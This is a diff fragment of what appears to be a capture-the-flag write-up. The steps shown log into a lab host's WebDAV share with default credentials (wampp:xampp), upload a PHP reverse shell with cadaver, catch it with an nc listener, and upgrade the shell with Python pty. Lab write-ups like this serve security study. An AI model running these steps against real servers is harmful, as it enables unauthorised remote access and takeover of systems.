@@ -11,14 +11,14 @@ gobuster dir -u http://10.201.92.148/ -w /usr/share/wordlists/dirb/common.txt -t
 curl -u wampp:xampp http://10.201.92.148/webdav/
 4. Connecting with cadaver and uploading reverse shell
 cadaver http://10.201.92.148/webdav/
-# Login with:
-# Username: wampp
-# Password: xampp
+Login with:
+Username: wampp
+Password: xampp
 
 put php-reverse-shell.php
 5. Starting netcat listener and triggering reverse shell
 nc -lvnp 1234
-# Then open in browser:
+Then open in browser:
 http://10.201.92.148/webdav/php-reverse-shell.php
 6. Upgrading shell and reading user flag
 python -c 'import pty; pty.spawn("/bin/bash")'
